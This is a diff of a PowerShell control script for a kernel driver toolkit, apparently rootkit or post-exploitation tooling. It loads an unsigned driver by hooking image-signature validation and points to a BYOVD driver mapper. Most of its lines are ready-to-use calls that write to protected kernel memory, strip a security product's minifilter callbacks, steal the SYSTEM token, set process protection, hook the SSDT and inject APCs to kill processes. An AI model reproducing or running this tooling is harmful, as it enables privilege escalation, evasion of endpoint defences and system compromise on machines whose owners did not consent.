@@ -214,21 +214,30 @@ sc start KernelHelper
 Clear-Host
 Write-Host
 
-if (-not (Test-Path Function:\Invoke-SeValidateImageHeaderHook)) {
-  Write-Error "Load PPLcontrol.ps1 for missing exports"
-  return
+$hFile    = 0L
+$IsLoaded = $null -ne (Get-KernelModuleList | ? Name -Match KernelHelper.sys)
+
+if (-not $IsLoaded) {   
+    if (-not (Test-Path Function:\Invoke-SeValidateImageHeaderHook)) {
+      Write-Error "Load PPLcontrol.ps1 for missing exports"
+      return
+    }
+
+    # Windows 11 Case, Must Disable HVCI
+    # Invoke-Driver, export from PPLcontrol.ps1
+    # Invoke-Driver -DriverPath 'D:\Working Project\KernelHelper.sys' -DeviceName KernelHelper
+    # $hFile = Session get from printOut
+
+    # Windows 10 Case, HVCI is off by design
+    # SeValidateImageHeaderHook, export from PPLcontrol.ps1
+    Invoke-SeValidateImageHeaderHook -Install
+    $hFile = Get-DriverHandle KernelHelper -LoadService
+    Invoke-SeValidateImageHeaderHook -Remove
 }
 
-# Windows 11 Case, Must Disable HVCI
-# Invoke-Driver, export from PPLcontrol.ps1
-# Invoke-Driver -DriverPath 'D:\Working Project\KernelHelper.sys' -DeviceName KernelHelper
-# $hFile = Session get from printOut
-
-# Windows 10 Case, HVCI is off by design
-# SeValidateImageHeaderHook, export from PPLcontrol.ps1
-Invoke-SeValidateImageHeaderHook -Install
-$hFile = Get-DriverHandle KernelHelper -LoadService
-Invoke-SeValidateImageHeaderHook -Remove
+if ($hFile -eq 0L) {
+  $hFile = Get-DriverHandle KernelHelper -LoadService
+}
 
 Assert-KernelHandle -Handle $hFile
 Write-Host
@@ -237,17 +246,126 @@ try {
     
     # Job here
 
+    # CPUID, MSRs & KPCR/IDT/GDT/TSS
+    # $cpuid = Invoke-Cpuid -Handle $hFile -FunctionId 0
+    # $lstar = (Read-CpuMsr -Handle $hFile -MsrIndex 0xC0000082).Value
+    # $gs    = (Read-CpuMsr -Handle $hFile -MsrIndex 0xC0000101).Value
+
     $ntMod  = Get-KernelModuleInfo -Handle $hFile -ModuleName 'ntoskrnl.exe'
     $ntBase = [Int64]$ntMod.ImageBase
 
-    # Page Set / Info
+    Get-KernelModuleList | ? Name -Match KernelHelper.sys
+    Get-KernelDriverList -Handle $hFile -DriverName KernelHelper.sys
+
+    # Manual driver mapping (AdvCare)
+    # Map-Driver -handle $hFile -DriverPath "D:\Software\MS Tools Pack\Post-Exploitation Tools\BYOVD\AdvCare.sys" -DriverName AdvCare -DeviceName AdvCare -DevicePrefix Device
+
+    # Parse object directory
+    # Parse-ObjectDirectory -Handle $hFile
+
+    # Resolve-SsdtTable -Handle $hFile -Table SSDT |
+    #    Format-Table -Property Index,RVA,PDB,FunctionVA,StackParams,Module,Name,Base,Sub -AutoSize
+
+    # Read Firmware tables
+    # Format-FirmwareTables -Handle $hFile
+    
+    # Enum kernel timers
+    # Enum-KernelTimer -Handle $hFile | ? Module -NE 'No DPC' | Sort -Property Module -Descending | Format-Table -AutoSize
+    
+    # Enum Callbacks
+    # Enum-Callback -Handle $hFile -Type Registry | Format-Table -AutoSize
+    # $Callbacks = Enum-FltMgrCallbacks -Handle $hFile -IncludeFilterOps #-StepDebug
+
+    <#
+    $Callbacks | Group-Object Frame, Filter, Instance, Scope, Slot, Flags, Callback, Module |
+        ForEach-Object {
+            $g = $_.Group[0]
+            [PSCustomObject]@{
+                Instances = $_.Count; Frame = $g.Frame; Filter = $g.Filter
+                Scope = $g.Scope; Volume = $g.Volume; Slot = $g.Slot
+                Flags = $g.Flags; Callback = $g.Callback; Instance = $g.Instance
+                Module = $g.Module
+            }
+        } | Sort-Object Frame, Filter, Scope, Slot |
+            Format-Table Instances, Frame, Filter, Scope, Volume, Slot, Flags, Callback, Instance, Module -AutoSize
+    #>
+
+    <#
+    Remove-FltCallback `
+        -Handle $hFile `
+        -FilterName 'cmdguard' `
+        -Method All
+    #>
+
+    # self-mapped PTE walk
+    Resolve-VaToPa -Handle $hFile -Va $ntBase #-Log
+    # SuperFetch Reverse walk
+    Resolve-KernelPhysicalAddress -Handle $hFile -TargetVA $ntBase #-Mode Kernel
+    # Cr3 Page Table Walk
+    Resolve-PageTableWalk -Handle $hFile -VA64 ([Int64]$ntBase) -ProcessID 4 | select -ExpandProperty PhysicalAddress
+    # MmGetPhysicalAddress Api
+    Convert-VirtualToPhysicalAddress -Handle $hFile -VirtualAddress $ntBase  | select -ExpandProperty PhysicalAddress
+
+    # Write Section, Even for read only section
+    # Can cause bsod, use with caution
+    # Map-KernelAddress {Bind} / Set-PageBits
+    # Write-KernelViaMdl / Write-KernelViaCr0
+    # Write-PhysicalMemory // Not bad way at all
+
+    # Bind Kernel Address to user
+    #[Int64]$TargetVA = (Get-NtBuildNumber).VA
+    #$BindRet = Map-KernelAddress -Handle $hFile -TargetVA $TargetVA #-Kernel -TargetPid ?
+    #[Marshal]::ReadInt16($BindRet.Pointer)
+    # Now Read/write VA. ! 
+    #UnMap-KernelAddress -BindResult $BindRet
+
+    # Page Pte Set / Info
     #$TargetVA = [Int64](Get-gCiOptionsAddress)
     #Test-PageBits -Handle $hFile -Execute
     #Set-PageBits  -Handle $hFile -VA $TargetVA -ProcessId 4 -Access ([PageAccess]::RWX)
     #Get-PageBits  -Handle $hFile -VA64 $TargetVA -ProcessId 4 | Format-List
+    # Now Read/write VA. ! 
 
-    # Resolve-SsdtTable -Handle $hFile -Table SSDT |
-    #    Format-Table -Property Index,RVA,PDB,FunctionVA,StackParams,Module,Name,Base,Sub -AutoSize
+    # P/A Write 
+    # $TargetVA = [Int64]-8787192274376
+    # $Data     = ([Byte[]][System.BitConverter]::GetBytes([Int32]2))
+    # $PA       = Resolve-VaToPa -Handle $hFile -Va $TargetVA
+    # Write-PhysicalMemory -Handle $hFile -PhysicalAddress $PA -Bytes $Data
+
+    # Write Kernel ViaMdl
+    # $TargetVA = [Int64]-8787192274376
+    # Write-KernelViaMdl -Handle $hFile -TargetVA $TargetVA -Data ([Byte[]][System.BitConverter]::GetBytes([Int32]2))
+    # Invoke-VARead -Handle $hFile -VA $TargetVA -BlockSize 4
+
+    # Write Kernel Via Cr0 Mode
+    # $TargetVA = [Int64]-8787192274376
+    # Write-KernelViaCr0 -Handle $hFile -TargetVA $TargetVA -Bytes ([Byte[]][System.BitConverter]::GetBytes([Int32]2))
+    # Invoke-VARead -Handle $hFile -VA $TargetVA -BlockSize 4
+
+    # Invoke-AtomicPatch
+    # $cur = Invoke-VARead -Handle $h -Address $addr -Size 8
+    # $old = [BitConverter]::ToInt64($cur, 0)
+    # $result = Invoke-AtomicPatch -Handle $h -TargetVA $addr -Expected $old -New 0x9090909090909090
+    # if ($result.Success) { "Patched!" }
+
+    # Read kernel VA & map PA -> user VA
+    # $ntVA = [Int64](Get-KernelModuleInfo -Handle $hFile -ModuleName 'ntoskrnl.exe').ImageBase
+    # $pa   = (Convert-VirtualToPhysicalAddress -Handle $hFile -VirtualAddress $ntVA).PhysicalAddress
+    # $view = Map-PhysicalMemoryView -Handle $hFile -PhysicalAddress ([Int64]$pa) -Size 4096
+    # Unmap-PhysicalMemoryView -Handle $hFile -MappedUserAddress $view.MappedUserAddress
+
+    # Execute arbitrary kernel function via APC injection
+    <#
+    $ProcID = Start-Process Notepad -PassThru | select -ExpandProperty Id
+    $FuncVA = $ntBase + [Int64](Resolve-SymbolRva -FunctionName 'PsTerminateProcess')
+    $eProc  = Get-ProcessEprocess -Handle $hFile -ProcessId $ProcID | select -ExpandProperty EprocessAddress
+    $Params = $([Int64]$eProc, 0L)
+    Inject-ThreadApc -Handle $hFile -ProcessId $ProcID -FunctionVA $FuncVA -Args $Params
+    #>
+
+    # Read process / VA / PA / page-table walk
+    # $pt = Resolve-PageTableWalk -Handle $hFile -VA64 ([Int64]$TargetVA) -ProcessID $PID
+    # (Read-PhysicalMemory -Handle $hFile -PhysicalAddress ([Int64]$pt.PhysicalAddress) -Size 8 -CacheType Cached).Bytes
 
     # Unhook Notepad process from ActiveList
     <#
@@ -301,88 +419,14 @@ try {
     Set-SsdtHook -Remove -Context $ctx
     #>
 
-    # Execute arbitrary kernel function via APC injection
-    <#
-    $ProcID = Start-Process Notepad -PassThru | select -ExpandProperty Id
-    $FuncVA = $ntBase + [Int64](Resolve-SymbolRva -FunctionName 'PsTerminateProcess')
-    $eProc  = Get-ProcessEprocess -Handle $hFile -ProcessId $ProcID | select -ExpandProperty EprocessAddress
-    $Params = $([Int64]$eProc, 0L)
-    Inject-ThreadApc -Handle $hFile -ProcessId $ProcID -FunctionVA $FuncVA -Args $Params
-    #>
+    # Get-ProcessList -Handle $hFile -Source CsrList | select -ExpandProperty Processes
+    # Get-EprocessInfo -Handle $hFile -ProcessId $PID
 
-    # Read Firmware tables
-    #Format-FirmwareTables -Handle $hFile
-    
-    # Enum kernel timers
-    #Enum-KernelTimer -Handle $hFile | ? Module -NE 'No DPC' | Sort -Property Module -Descending | Format-Table -AutoSize
-    
-    # Enum Callbacks
-    #Enum-Callback -Handle $hFile -Type Registry | Format-Table -AutoSize
-    #$Callbacks = Enum-FltMgrCallbacks -Handle $hFile -IncludeFilterOps #-StepDebug
-    <#
-    $Callbacks | Group-Object Frame, Filter, Instance, Scope, Slot, Flags, Callback, Module |
-        ForEach-Object {
-            $g = $_.Group[0]
-            [PSCustomObject]@{
-                Instances = $_.Count; Frame = $g.Frame; Filter = $g.Filter
-                Scope = $g.Scope; Volume = $g.Volume; Slot = $g.Slot
-                Flags = $g.Flags; Callback = $g.Callback; Instance = $g.Instance
-                Module = $g.Module
-            }
-        } | Sort-Object Frame, Filter, Scope, Slot |
-            Format-Table Instances, Frame, Filter, Scope, Volume, Slot, Flags, Callback, Instance, Module -AutoSize
-    #>
-    <#
-    Remove-FltCallback `
-        -Handle $hFile `
-        -FilterName 'cmdguard' `
-        -Method All
-    #>
-
-    # self-mapped PTE walk
-    Resolve-VaToPa -Handle $hFile -Va $ntBase #-Log
-    # SuperFetch Reverse walk
-    Resolve-KernelPhysicalAddress -Handle $hFile -TargetVA $ntBase #-Mode Kernel
-    # Cr3 Page Table Walk
-    Resolve-PageTableWalk -Handle $hFile -VA64 ([Int64]$ntBase) -ProcessID 4 | select -ExpandProperty PhysicalAddress
-    # MmGetPhysicalAddress Api
-    Convert-VirtualToPhysicalAddress -Handle $hFile -VirtualAddress $ntBase  | select -ExpandProperty PhysicalAddress
-
-    #Get-ProcessList -Handle $hFile -Source CsrList | select -ExpandProperty Processes
-    #Get-EprocessInfo -Handle $hFile -ProcessId $PID
-
-    #Set-ProcessToken -Handle $hFile -SourcePid 4 -TargetPid $PID
-    #Set-ProcessProtection -Handle $hFile -ProcessId $PID -Signer WinTcb -Type PP
-
-    # Bind Kernel Address to user
-    #[Int64]$TargetVA = (Get-NtBuildNumber).VA
-    #$BindRet = Map-KernelAddress -Handle $hFile -TargetVA $TargetVA #-Kernel -TargetPid ?
-    #[Marshal]::ReadInt16($BindRet.Pointer)
-    #UnMap-KernelAddress -BindResult $BindRet
+    # Set-ProcessToken -Handle $hFile -SourcePid 4 -TargetPid $PID
+    # Set-ProcessProtection -Handle $hFile -ProcessId $PID -Signer WinTcb -Type PP
 
     # Get Thread Info For Specific Process
-    #Get-ThreadInfo -Handle $hFile -ProcessID $PID -Format
-
-    # Parse object directory
-    # Parse-ObjectDirectory -Handle $hFile
-
-    # Read kernel VA & map PA -> user VA
-    # $ntVA = [Int64](Get-KernelModuleInfo -Handle $hFile -ModuleName 'ntoskrnl.exe').ImageBase
-    # $pa   = (Convert-VirtualToPhysicalAddress -Handle $hFile -VirtualAddress $ntVA).PhysicalAddress
-    # $view = Map-PhysicalMemoryView -Handle $hFile -PhysicalAddress ([Int64]$pa) -Size 4096
-    # Unmap-PhysicalMemoryView -Handle $hFile -MappedUserAddress $view.MappedUserAddress
-
-    # Read process / VA / PA / page-table walk
-    # $pt = Resolve-PageTableWalk -Handle $hFile -VA64 ([Int64]$TargetVA) -ProcessID $PID
-    # (Read-PhysicalMemory -Handle $hFile -PhysicalAddress ([Int64]$pt.PhysicalAddress) -Size 8 -CacheType Cached).Bytes
-
-    # CPUID, MSRs & KPCR/IDT/GDT/TSS
-    # $cpuid = Invoke-Cpuid -Handle $hFile -FunctionId 0
-    # $lstar = (Read-CpuMsr -Handle $hFile -MsrIndex 0xC0000082).Value
-    # $gs    = (Read-CpuMsr -Handle $hFile -MsrIndex 0xC0000101).Value
-
-    # Manual driver mapping (AdvCare)
-    # Map-Driver -handle $hFile -DriverPath "D:\Software\MS Tools Pack\Post-Exploitation Tools\BYOVD\AdvCare.sys" -DriverName AdvCare -DeviceName AdvCare -DevicePrefix Device
+    # Get-ThreadInfo -Handle $hFile -ProcessID $PID -Format
 }
 finally {
   Release-IntPtr $hFile -Method NtHandle
